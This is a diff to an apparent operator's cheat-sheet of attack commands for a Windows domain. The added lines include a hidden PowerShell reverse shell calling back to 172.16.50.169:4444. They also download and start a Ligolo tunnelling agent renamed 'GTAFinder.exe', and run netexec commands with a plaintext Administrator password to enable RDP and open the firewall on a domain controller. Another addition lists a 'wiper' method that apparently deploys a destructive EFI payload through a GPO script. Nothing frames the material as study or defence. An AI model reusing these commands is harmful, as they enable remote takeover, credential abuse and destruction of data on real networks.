@@ -23,11 +23,11 @@ Set-ExecutionPolicy -ExecutionPolicy Bypass -Scope CurrentUser -Force
 
 ligolo agent:
     iwr:
-iwr "http://172.16.50.169:8080/net_svc.exe" -o net_svc.exe
+iwr "http://172.16.50.169:8080/GTAFinder.exe" -o GTAFinder.exe
 Set-ExecutionPolicy -ExecutionPolicy Bypass -Scope CurrentUser -Force
 
     curl.exe:
-curl.exe -fL "http://172.16.50.169:8080/net_svc.exe" -o net_svc.exe
+curl.exe -fL "http://172.16.50.169:8080/GTAFinder.exe" -o GTAFinder.exe
 Set-ExecutionPolicy -ExecutionPolicy Bypass -Scope CurrentUser -Force
 
 
@@ -104,3 +104,23 @@ ps2exe -inputFile .\PS1-er\GO-CRAZY\goCrazyNoisey.ps1 -outputFile .\PS1-er\GO-CR
     CamGobblerAgent:
 .\PS1-er\pyins.ps1 -Distpath .\PY-er\CAM\EXE-er\ -PYscript .\PY-er\CAM\agent\camGobblerAgent.py -NoWindow
 
+REV-SHELL-RAW:
+Start-Process powershell -Credential $cred -WindowStyle Hidden -ArgumentList '-nop -w hidden -c "$client = New-Object System.Net.Sockets.TCPClient(''172.16.50.169'',4444);$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String );$sendback2 = $sendback + ''PS '' + (pwd).Path + ''> '';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()"'
+
+Start Ligolo-Agent
+start-process -FilePath "C:\DataFolder\GTAFinder.exe" -ArgumentList @("-connect 172.16.50.169:11601", "-ignore-cert")
+
+ICACLS WIERD STRAT:
+icacls "C:\DataFolder\ticket.kirbi" /grant "$env:USERNAME":F
+
+ALLOW RDP ON DC:
+netexec smb 192.168.70.10 -u Administrator -p 'Superhemmelig123!' -d corp.nvidia.test -x 'reg add "HKEY_LOCAL_MACHINE\SYSTEM\CurrentControlSet\Control\Terminal Server" /v fDenyTSConnections /t REG_DWORD /d 0 /f'
+netexec smb 192.168.70.10 -u Administrator -p 'Superhemmelig123!' -d corp.nvidia.test -x 'netsh advfirewall firewall set rule group="remote desktop" new enable=Yes'
+
+
+NEW WHIPER METHOD:
+C2-app\PS1-er\shutdownGPO.ps1 
+C2-app\PS1-er\EFI\ItsOverBuddy.ps1 
+C2-app\PS1-er\EFI\boot_hello_text.efi
+
+CMD -> shutdownGPO.ps1 -SourceScript ItsOverBuddy.ps1 -SourceExtraFile boot_hello_text.efi
